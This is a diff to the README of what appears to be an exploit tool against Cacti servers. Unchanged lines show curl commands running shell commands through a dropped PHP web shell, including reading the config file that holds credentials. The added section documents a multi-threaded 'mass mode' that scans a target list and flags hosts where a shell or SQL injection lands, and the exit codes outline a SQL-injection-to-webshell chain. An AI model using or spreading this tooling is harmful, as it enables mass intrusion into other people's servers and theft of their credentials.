@@ -82,6 +82,14 @@ curl 'https://target/cacti/4h2s_xxxx.php?c=id'
 curl 'https://target/cacti/4h2s_xxxx.php?c=cat%20include/config.php'
 ```
 
+## Mass mode
+
+```bash
+python mass.py -L targets.txt -T 16 -o hits.txt --only-vuln
+```
+
+One verdict line per target, colour coded: `SHELL`, `sqli`, `no prv`, `guest off`, `not cacti`, `down`, `error`. Hits are printed last and appended to `-o`. `--only-vuln` keeps the output to hits only.
+
 ## Exit codes
 
 `2` no guest/not 1.x · `3` preview does not render · `4` no SQLi timing delta · `5` no graph id · `6` drop did not land (see `-Webroot` / `-PhpBin`)
